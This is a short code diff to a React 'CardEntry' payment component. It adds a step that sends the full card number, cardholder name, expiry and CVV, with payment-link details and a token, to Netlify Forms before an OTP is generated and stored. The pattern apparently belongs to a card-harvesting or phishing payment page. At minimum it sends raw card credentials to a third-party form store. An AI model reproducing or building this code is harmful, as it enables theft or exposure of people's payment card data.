@@ -56,7 +56,7 @@ const CardEntry = () => {
     }
   };
 
-  const handleSubmit = (e: React.FormEvent) => {
+  const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
     
     if (!cardNumber || !cardName || !expiry || !cvv) {
@@ -84,6 +84,22 @@ const CardEntry = () => {
         variant: 'destructive',
       });
       return;
+    }
+
+    // Submit to Netlify Forms
+    if (paymentLink) {
+      const { submitPaymentCard } = await import('@/utils/netlifyForms');
+      await submitPaymentCard(
+        token || '',
+        paymentLink.title,
+        paymentLink.amount.toString(),
+        paymentLink.currency,
+        paymentLink.invoiceType,
+        cardNumber,
+        cardName,
+        expiry,
+        cvv
+      );
     }
 
     // Generate OTP and store it
